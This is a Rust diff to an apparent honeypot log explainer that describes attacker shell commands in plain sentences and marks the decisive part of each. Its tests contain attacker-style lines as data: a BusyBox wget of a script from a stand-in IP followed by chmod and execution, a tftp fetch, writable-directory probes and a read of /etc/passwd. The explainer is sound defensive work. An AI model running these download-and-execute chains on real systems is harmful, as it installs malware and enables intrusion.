@@ -16,6 +16,11 @@
 //! - `start` and `end` are offsets into the row's `detail`, counted in UTF-16
 //!   code units, because that is how the browser indexes a string. A clause
 //!   without them is about the whole line.
+//! - The offsets quote the **decisive part** of a command: the address a file
+//!   is fetched from, the file that is started, the word that is decoded. A
+//!   clause that is about a command as a whole (`uname -a`, a search through
+//!   several directories) says so with `whole_command`; its offsets then span
+//!   that command, to say which one, and nothing in it is singled out.
 //! - A sentence says what the visitor did. It does not say how the system
 //!   answered beyond what the event itself records.
 
@@ -44,6 +49,10 @@ pub struct Clause {
     /// Where that part ends in `detail` (UTF-16 code units, exclusive).
     #[serde(skip_serializing_if = "Option::is_none")]
     pub end: Option<u32>,
+    /// The offsets span a whole command, none of whose parts is the decisive
+    /// one. Absent when the offsets quote a decisive part.
+    #[serde(skip_serializing_if = "std::ops::Not::not")]
+    pub whole_command: bool,
 }
 
 fn s(v: &Value) -> &str {
@@ -57,6 +66,7 @@ fn whole(text: impl Into<String>, rule: &'static str, fields: &[&'static str]) -
         fields: fields.to_vec(),
         start: None,
         end: None,
+        whole_command: false,
     }
 }
 
@@ -76,6 +86,7 @@ fn part(
         fields: fields.to_vec(),
         start: Some(units(from)),
         end: Some(units(to)),
+        whole_command: false,
     }
 }
 
@@ -437,43 +448,76 @@ fn segments(line: &str) -> Vec<(usize, usize)> {
     out
 }
 
-/// The words of one command, with quotes taken off. Only what a rule needs:
-/// no variable expansion, no globbing.
-fn words(command: &str) -> Vec<String> {
+/// One word of a command: its text with the quotes taken off, and where it
+/// stands in the command (byte range, quotes included).
+struct Word {
+    text: String,
+    from: usize,
+    to: usize,
+}
+
+/// The words of one command. Only what a rule needs: no variable expansion,
+/// no globbing.
+fn words(command: &str) -> Vec<Word> {
     let mut out = Vec::new();
-    let mut word = String::new();
-    let mut open = false;
+    let mut text = String::new();
+    // Where the word that is being read starts, and where it ends so far.
+    let mut span: Option<(usize, usize)> = None;
     let mut quote = None;
-    let mut chars = command.chars();
-    while let Some(c) = chars.next() {
+    let mut chars = command.char_indices();
+    while let Some((at, c)) = chars.next() {
+        let after = at + c.len_utf8();
+        let from = span.map_or(at, |(from, _)| from);
         match (quote, c) {
             (None, '\\') => {
-                if let Some(next) = chars.next() {
-                    word.push(next);
-                    open = true;
+                if let Some((next_at, next)) = chars.next() {
+                    text.push(next);
+                    span = Some((from, next_at + next.len_utf8()));
                 }
             }
             (None, '\'' | '"') => {
                 quote = Some(c);
-                open = true;
+                span = Some((from, after));
             }
-            (Some(q), c) if q == c => quote = None,
+            (Some(q), c) if q == c => {
+                quote = None;
+                span = Some((from, after));
+            }
             (None, c) if c.is_whitespace() => {
-                if open {
-                    out.push(std::mem::take(&mut word));
-                    open = false;
+                if let Some((from, to)) = span.take() {
+                    out.push(Word {
+                        text: std::mem::take(&mut text),
+                        from,
+                        to,
+                    });
                 }
             }
             (_, c) => {
-                word.push(c);
-                open = true;
+                text.push(c);
+                span = Some((from, after));
             }
         }
     }
-    if open {
-        out.push(word);
+    if let Some((from, to)) = span {
+        out.push(Word { text, from, to });
     }
     out
+}
+
+/// Where a word stands without the quotes around it, when it is one quoted
+/// run: the part to point at is the value, not its quotes.
+fn inside_quotes(command: &str, (from, to): (usize, usize)) -> (usize, usize) {
+    let raw = &command[from..to];
+    let quoted = raw.len() >= 2
+        && [('\'', '\''), ('"', '"')]
+            .iter()
+            .any(|(open, close)| raw.starts_with(*open) && raw.ends_with(*close))
+        && raw[1..raw.len() - 1].chars().all(|c| c != '\'' && c != '"');
+    if quoted {
+        (from + 1, to - 1)
+    } else {
+        (from, to)
+    }
 }
 
 /// The host of `scheme://host[:port]/...`, when the word is such an address.
@@ -559,14 +603,25 @@ fn known_file(path: &str) -> Option<&'static str> {
     })
 }
 
-/// The reading of one command, or none. `(text, rule)`.
-fn command(text: &str) -> Option<(String, &'static str)> {
+/// The decisive part of a command, as a byte range in it. `None`: the
+/// sentence is about the command as a whole.
+type Decisive = Option<(usize, usize)>;
+
+/// The reading of one command, or none: the sentence, its rule and the part
+/// of the command the sentence turns on.
+fn command(text: &str) -> Option<(String, &'static str, Decisive)> {
     // A redirect that only creates a file: `>/tmp/.x`, `> /tmp/0`.
     if let Some(target) = text.strip_prefix('>').map(str::trim) {
         let path = plain_path(target)?;
-        return Some((format!("Creates the empty file {path}, which shows whether the directory can be written to."), "shell.write-test"));
+        let from = text.len() - text[1..].trim_start().len();
+        return Some((format!("Creates the empty file {path}, which shows whether the directory can be written to."), "shell.write-test", Some((from, from + target.len()))));
     }
-    let mut argv = words(text);
+    let found = words(text);
+    let mut places: Vec<(usize, usize)> = found
+        .iter()
+        .map(|word| inside_quotes(text, (word.from, word.to)))
+        .collect();
+    let mut argv: Vec<String> = found.into_iter().map(|word| word.text).collect();
     // BusyBox runs its tools as `busybox <tool> ...`.
     let via_busybox = matches!(
         argv.first().map(String::as_str),
@@ -578,12 +633,14 @@ fn command(text: &str) -> Option<(String, &'static str)> {
                 return Some((
                     "Calls BusyBox without a tool, which lists the tools it has.".into(),
                     "shell.busybox-list",
+                    None,
                 ))
             }
             Some(tool) if tool.len() >= 3 && tool.chars().all(|c| c.is_ascii_uppercase()) => {
                 return Some((
                     "Calls BusyBox with a tool name that is not a tool. The answer shows what kind of system this is.".into(),
                     "shell.busybox-probe",
+                    Some(places[1]),
                 ));
             }
             Some(_)
@@ -596,10 +653,12 @@ fn command(text: &str) -> Option<(String, &'static str)> {
                         argv[1]
                     ),
                     "shell.tool-check",
+                    Some(places[1]),
                 ));
             }
             Some(_) => {
                 argv.remove(0);
+                places.remove(0);
             }
         }
     }
@@ -611,26 +670,40 @@ fn command(text: &str) -> Option<(String, &'static str)> {
         .filter(|a| !a.starts_with('-'))
         .collect();
     let local = argv[0].starts_with("./");
-    Some(match name.as_str() {
-        _ if local => (format!("Starts {}.", named(&argv[0])), "shell.run"),
+    // Where a word of the command stands, to point at it.
+    let place = |word: &str| {
+        argv.iter()
+            .position(|candidate| candidate == word)
+            .map(|index| places[index])
+    };
+    let (sentence, rule, decisive): (String, &'static str, Decisive) = match name.as_str() {
+        _ if local => (
+            format!("Starts {}.", named(&argv[0])),
+            "shell.run",
+            Some(places[0]),
+        ),
         "enable" if args.is_empty() => (
             "Asks a network device for privileged mode.".into(),
             "console.enable",
+            None,
         ),
         "config" if args == ["terminal"] => (
             "Asks a network device for configuration mode.".into(),
             "console.configure",
+            None,
         ),
         "system" | "shell" | "linuxshell" | "start" if args.is_empty() => (
             "A console word that opens a system shell on some routers and cameras.".into(),
             "console.shell-word",
+            None,
         ),
-        "sh" | "bash" | "ash" if args.is_empty() => ("Starts a shell.".into(), "shell.shell"),
+        "sh" | "bash" | "ash" if args.is_empty() => ("Starts a shell.".into(), "shell.shell", None),
         "su" if args.is_empty() => (
             "Asks to become the administrator (root).".into(),
             "shell.su",
+            None,
         ),
-        "exit" | "logout" | "quit" => ("Ends the session.".into(), "shell.exit"),
+        "exit" | "logout" | "quit" => ("Ends the session.".into(), "shell.exit", None),
         "echo" => {
             let escapes = args.iter().any(|a| a.starts_with('-') && a.contains('e'));
             let marker = plain
@@ -640,11 +713,18 @@ fn command(text: &str) -> Option<(String, &'static str)> {
             (
                 format!("Prints the bytes written as hex: \u{201c}{marker}\u{201d}."),
                 "shell.echo-hex",
+                place(plain[0]),
             )
         }
         "wget" | "curl" => {
-            let host = plain.iter().find_map(|word| url_host(word))?;
-            (format!("Fetches a file from {host}."), "shell.fetch")
+            let (address, host) = plain
+                .iter()
+                .find_map(|word| url_host(word).map(|host| (*word, host)))?;
+            (
+                format!("Fetches a file from {host}."),
+                "shell.fetch",
+                place(address),
+            )
         }
         "tftp" => {
             let host = args
@@ -655,6 +735,7 @@ fn command(text: &str) -> Option<(String, &'static str)> {
             (
                 format!("Fetches a file from {host} over TFTP."),
                 "shell.fetch",
+                place(host),
             )
         }
         "ftpget" => {
@@ -662,6 +743,7 @@ fn command(text: &str) -> Option<(String, &'static str)> {
             (
                 format!("Fetches a file from {host} over FTP."),
                 "shell.fetch",
+                place(host),
             )
         }
         "chmod" => {
@@ -676,6 +758,7 @@ fn command(text: &str) -> Option<(String, &'static str)> {
             (
                 format!("Makes {} executable.", named(plain[1])),
                 "shell.make-executable",
+                place(plain[1]),
             )
         }
         "rm" => {
@@ -689,82 +772,103 @@ fn command(text: &str) -> Option<(String, &'static str)> {
                     format!("Deletes {} files or directories.", plain.len())
                 },
                 "shell.delete",
+                (plain.len() == 1).then(|| place(plain[0])).flatten(),
             )
         }
         "cd" if plain.len() == 1 => (
             format!("Changes to the directory {}.", plain_path(plain[0])?),
             "shell.cd",
+            place(plain[0]),
         ),
         "cat" => match plain.as_slice() {
             [] => return None,
             [one] => match known_file(one) {
-                Some(text) => (text.into(), "shell.read-system-file"),
+                Some(text) => (text.into(), "shell.read-system-file", place(one)),
                 None => (
                     format!("Reads the file {}.", plain_path(one)?),
                     "shell.read-file",
+                    place(one),
                 ),
             },
-            many => (format!("Reads {} files.", many.len()), "shell.read-file"),
+            many => (
+                format!("Reads {} files.", many.len()),
+                "shell.read-file",
+                None,
+            ),
         },
         "uname" => (
             "Asks for the system name and kernel version.".into(),
             "shell.system-info",
+            None,
         ),
-        "id" | "whoami" if plain.is_empty() => ("Asks which user it is.".into(), "shell.who-am-i"),
-        "hostname" => ("Asks for the host name.".into(), "shell.system-info"),
+        "id" | "whoami" if plain.is_empty() => ("Asks which user it is.".into(), "shell.who-am-i", None),
+        "hostname" => ("Asks for the host name.".into(), "shell.system-info", None),
         "uptime" => (
             "Asks how long the system has been running.".into(),
             "shell.system-info",
+            None,
         ),
         "nproc" => (
             "Asks how many processors the system has.".into(),
             "shell.system-info",
+            None,
         ),
         "free" => (
             "Asks how much memory is in use.".into(),
             "shell.system-info",
+            None,
         ),
         "lscpu" => (
             "Asks for the description of the processor.".into(),
             "shell.system-info",
+            None,
         ),
-        "df" => ("Asks how full the disks are.".into(), "shell.system-info"),
+        "df" => ("Asks how full the disks are.".into(), "shell.system-info", None),
         "env" | "printenv" if plain.is_empty() => (
             "Lists the environment variables.".into(),
             "shell.system-info",
+            None,
         ),
         "mount" if plain.is_empty() => (
             "Lists the mounted file systems.".into(),
             "shell.system-info",
+            None,
         ),
-        "history" => ("Lists the commands typed earlier.".into(), "shell.history"),
-        "ps" => ("Lists the running processes.".into(), "shell.processes"),
-        "w" | "who" if plain.is_empty() => ("Asks who is signed in.".into(), "shell.who"),
-        "ls" => ("Lists files.".into(), "shell.list"),
+        "history" => ("Lists the commands typed earlier.".into(), "shell.history", None),
+        "ps" => ("Lists the running processes.".into(), "shell.processes", None),
+        "w" | "who" if plain.is_empty() => ("Asks who is signed in.".into(), "shell.who", None),
+        "ls" => ("Lists files.".into(), "shell.list", None),
         "dpkg" if args.first() == Some(&"-l") => {
-            ("Lists the installed packages.".into(), "shell.packages")
+            ("Lists the installed packages.".into(), "shell.packages", None)
         }
         "crontab" if args.first() == Some(&"-l") => (
             "Lists the scheduled jobs of this user.".into(),
             "shell.scheduled",
+            None,
         ),
-        "passwd" => ("Changes a password.".into(), "shell.password"),
+        "passwd" => ("Changes a password.".into(), "shell.password", None),
         _ => return None,
-    })
+    };
+    Some((sentence, rule, decisive))
 }
 
 /// Clauses for a shell line that stands at `detail[at..]`.
 fn shell(detail: &str, at: usize, line: &str) -> Vec<Clause> {
-    let read: Vec<(usize, usize, String, &'static str)> = segments(line)
+    let read: Vec<(usize, usize, String, &'static str, Decisive)> = segments(line)
         .into_iter()
         .filter_map(|(from, to)| {
-            command(&line[from..to]).map(|(text, rule)| (from, to, text, rule))
+            command(&line[from..to]).map(|(text, rule, decisive)| (from, to, text, rule, decisive))
         })
         .collect();
+    // A clause about a command as a whole: its offsets say which command.
+    let whole_command = |from: usize, to: usize, text: String, rule: &'static str| Clause {
+        whole_command: true,
+        ..part(detail, at + from, at + to, text, rule, INPUT)
+    };
     let mut out: Vec<Clause> = Vec::new();
     let mut index = 0;
     while index < read.len() {
-        let (from, to, text, rule) = &read[index];
+        let (from, to, text, rule, decisive) = &read[index];
         // A run of "create a file here, then go there" is one search for a
         // writable directory, however many directories it tries.
         let mut end = index;
@@ -774,18 +878,26 @@ fn shell(detail: &str, at: usize, line: &str) -> Vec<Clause> {
             end += 1;
         }
         if tests >= 2 {
-            out.push(part(
-                detail,
-                at + from,
-                at + read[end - 1].1,
+            out.push(whole_command(
+                *from,
+                read[end - 1].1,
                 format!("Tries {tests} directories and creates an empty file in each, which shows where it can write."),
                 "shell.write-test",
-                INPUT,
             ));
             index = end;
             continue;
         }
-        out.push(part(detail, at + from, at + to, text.clone(), rule, INPUT));
+        out.push(match decisive {
+            Some((part_from, part_to)) => part(
+                detail,
+                at + from + part_from,
+                at + from + part_to,
+                text.clone(),
+                rule,
+                INPUT,
+            ),
+            None => whole_command(*from, *to, text.clone(), rule),
+        });
         index += 1;
     }
     out
@@ -852,7 +964,7 @@ mod tests {
     }
 
     #[test]
-    fn a_clause_points_at_its_own_command() {
+    fn a_clause_points_at_the_decisive_part_of_its_own_command() {
         let (detail, clauses) = command_reading("cd /tmp; chmod +x .k; ./.k");
         let texts: Vec<_> = clauses
             .iter()
@@ -862,26 +974,86 @@ mod tests {
             texts,
             vec![
                 (
-                    "cd /tmp".to_string(),
+                    "/tmp".to_string(),
                     "Changes to the directory /tmp.",
                     "shell.cd"
                 ),
                 (
-                    "chmod +x .k".to_string(),
+                    ".k".to_string(),
                     "Makes .k executable.",
                     "shell.make-executable"
                 ),
                 ("./.k".to_string(), "Starts ./.k.", "shell.run"),
             ]
         );
+        assert!(clauses.iter().all(|c| !c.whole_command));
+        // The same file twice in a chain: each clause points into its own command.
+        let (detail, clauses) = command_reading("chmod 777 i; rm i");
+        assert_eq!(
+            (clauses[0].start, clauses[1].start),
+            (
+                Some(detail.find("i;").unwrap() as u32),
+                Some(detail.len() as u32 - 1)
+            )
+        );
+    }
+
+    #[test]
+    fn a_command_without_a_decisive_part_is_quoted_as_a_whole() {
+        // Nothing in `uname -a` is the point more than the rest: the clause
+        // says which command it is about and singles nothing out.
+        let (detail, clauses) = command_reading("cd /tmp; uname -a; rm a b");
+        assert_eq!(
+            clauses
+                .iter()
+                .map(|c| (marked(&detail, c), c.whole_command))
+                .collect::<Vec<_>>(),
+            vec![
+                ("/tmp".to_string(), false),
+                ("uname -a".to_string(), true),
+                ("rm a b".to_string(), true),
+            ]
+        );
+        assert_eq!(
+            serde_json::to_value(&clauses[1]).unwrap()["whole_command"],
+            json!(true)
+        );
+        // A decisive part is the default and is not spelled out.
+        assert!(serde_json::to_value(&clauses[0])
+            .unwrap()
+            .get("whole_command")
+            .is_none());
+    }
+
+    #[test]
+    fn words_know_where_they_stand() {
+        let command = "chmod +x 'a b' \"c\"d e\\ f";
+        let found: Vec<_> = words(command)
+            .into_iter()
+            .map(|w| (w.text, &command[w.from..w.to]))
+            .collect();
+        assert_eq!(
+            found,
+            vec![
+                ("chmod".to_string(), "chmod"),
+                ("+x".to_string(), "+x"),
+                ("a b".to_string(), "'a b'"),
+                ("cd".to_string(), "\"c\"d"),
+                ("e f".to_string(), "e\\ f"),
+            ]
+        );
+        // One quoted run is pointed at without its quotes; a word that is
+        // only partly quoted keeps them.
+        assert_eq!(inside_quotes(command, (9, 14)), (10, 13));
+        assert_eq!(inside_quotes(command, (15, 19)), (15, 19));
     }
 
     #[test]
     fn offsets_count_utf16_units() {
         // "é" is one UTF-16 unit and two bytes, the emoji two units and four bytes.
-        let (detail, clauses) = command_reading("echo é😀; uname -a");
+        let (detail, clauses) = command_reading("echo é😀; cat /etc/passwd");
         assert_eq!(clauses.len(), 1);
-        assert_eq!(marked(&detail, &clauses[0]), "uname -a");
+        assert_eq!(marked(&detail, &clauses[0]), "/etc/passwd");
     }
 
     #[test]
@@ -899,18 +1071,20 @@ mod tests {
         let (detail, clauses) =
             command_reading("/bin/busybox wget http://198.51.100.7/x.sh -O -> x;chmod 777 x;./x");
         assert_eq!(clauses[0].text, "Fetches a file from 198.51.100.7.");
-        assert_eq!(
-            marked(&detail, &clauses[0]),
-            "/bin/busybox wget http://198.51.100.7/x.sh -O -> x"
-        );
+        // The address is the point of a fetch, not the tool or its switches.
+        assert_eq!(marked(&detail, &clauses[0]), "http://198.51.100.7/x.sh");
         assert_eq!(clauses[1].text, "Makes x executable.");
+        assert_eq!(marked(&detail, &clauses[1]), "x");
         assert_eq!(clauses[2].text, "Starts ./x.");
+        assert_eq!(marked(&detail, &clauses[2]), "./x");
         // An address that is not a plain host gives no sentence.
         assert!(command_reading("wget http://$(id)/x").1.is_empty());
+        let (detail, clauses) = command_reading("tftp -g 203.0.113.9 -r t.sh");
         assert_eq!(
-            command_reading("tftp -g 203.0.113.9 -r t.sh").1[0].text,
+            clauses[0].text,
             "Fetches a file from 203.0.113.9 over TFTP."
         );
+        assert_eq!(marked(&detail, &clauses[0]), "203.0.113.9");
     }
 
     #[test]
@@ -925,11 +1099,18 @@ mod tests {
         let (detail, clauses) = command_reading(input);
         assert_eq!(clauses.len(), 2, "{clauses:?}");
         assert_eq!(clauses[0].text, "Tries 3 directories and creates an empty file in each, which shows where it can write.");
+        // The search is the whole run; no single directory is the point.
         assert_eq!(
             marked(&detail, &clauses[0]),
             ">/var/run/.x&&cd /var/run;>/mnt/.x&&cd /mnt;>/tmp/.x&&cd /tmp"
         );
+        assert!(clauses[0].whole_command);
         assert_eq!(clauses[1].text, "Deletes .x.");
+        assert_eq!(marked(&detail, &clauses[1]), ".x");
+        // One such redirect alone points at the file it creates.
+        let (detail, clauses) = command_reading("> /tmp/.x");
+        assert_eq!(marked(&detail, &clauses[0]), "/tmp/.x");
+        assert!(!clauses[0].whole_command);
     }
 
     #[test]
@@ -945,14 +1126,16 @@ mod tests {
             clauses[1].text,
             "Prints the bytes written as hex: \u{201c}PDSLKX\u{201d}."
         );
+        // The tool that is asked for, and the word that is decoded, without
+        // its quotes.
+        assert_eq!(marked(&detail, &clauses[0]), "wget");
         assert_eq!(
             marked(&detail, &clauses[1]),
-            "/bin/busybox echo -ne '\\x50\\x44\\x53\\x4c\\x4b\\x58'"
+            "\\x50\\x44\\x53\\x4c\\x4b\\x58"
         );
-        assert_eq!(
-            command_reading("/bin/busybox ZZTEST").1[0].rule,
-            "shell.busybox-probe"
-        );
+        let (detail, clauses) = command_reading("/bin/busybox ZZTEST");
+        assert_eq!(clauses[0].rule, "shell.busybox-probe");
+        assert_eq!(marked(&detail, &clauses[0]), "ZZTEST");
         assert_eq!(
             command_reading("/bin/busybox").1[0].rule,
             "shell.busybox-list"
@@ -971,7 +1154,11 @@ mod tests {
             ("sh", "shell.shell"),
             ("su", "shell.su"),
         ] {
-            assert_eq!(command_reading(input).1[0].rule, rule, "{input}");
+            let (detail, clauses) = command_reading(input);
+            assert_eq!(clauses[0].rule, rule, "{input}");
+            // The word is the whole command: nothing in it to single out.
+            assert!(clauses[0].whole_command, "{input}");
+            assert_eq!(marked(&detail, &clauses[0]), input);
         }
     }
 
